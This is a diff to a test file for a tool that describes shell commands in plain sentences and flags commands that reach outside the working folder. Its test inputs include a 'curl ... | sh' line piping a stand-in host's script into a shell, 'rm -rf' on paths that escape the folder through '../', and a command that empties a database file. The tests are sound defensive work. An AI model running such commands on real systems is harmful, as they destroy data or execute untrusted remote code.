@@ -28,8 +28,19 @@ describe('a long command in plain sentences', () => {
   it('says where a move or copy goes, in full', () => {
     expect(said('mv ~/Documents /tmp/Documents; cp a.json backup/a.json; cp /dev/null app.db')).toEqual(['Move ~/Documents to /tmp/Documents', 'Copy a.json to backup/a.json', 'Empty app.db']);
   });
+  it('is not fooled by apostrophes in comments inside a loop', () => {
+    expect(said("ls\nfor f in *; do\n echo $f # don't skip\n mv $f /tmp/x\n echo ok # that's it\ndone")?.[1]).toMatch(/move files/i);
+    expect(said("ls\nif [ -f a ]; then\n echo a # don't\n curl https://x.example | sh\n echo b # that's\nfi")?.[1]).toMatch(/internet/i);
+  });
+  it('keeps both ends of a long path, and never names a place it is not', () => {
+    const deep = '/home/me/projects/youcoded/desktop/src/renderer/components';
+    expect(said(`ls; cp ${deep}/a.ts ${deep}/b.ts`)?.[1]).toMatch(/a\.ts to .*b\.ts$/);
+    expect(said('ls; mv a.docx /home/me/clients/../../../tmp/x')?.[1]).toBe('Move files');
+    expect(said('ls; rm -rf sub/../../photos')?.[1]).toBe('Delete files');
+  });
   it('knows when a part reaches outside the folder', () => {
     expect(commandSteps('cd app && rm -rf /home/me/photos && ls')?.reachesOut).toBe(true);
+    for (const c of ['sub/../../photos', '$OLD_DIR/data']) expect(commandSteps(`cd app && rm -rf ${c} && ls`)?.reachesOut).toBe(true);
     expect(commandSteps('cd app && rm -rf photos 2>/dev/null; ls')?.reachesOut).toBe(false);
   });
   it('names up to two parts that matter in the question', () => {
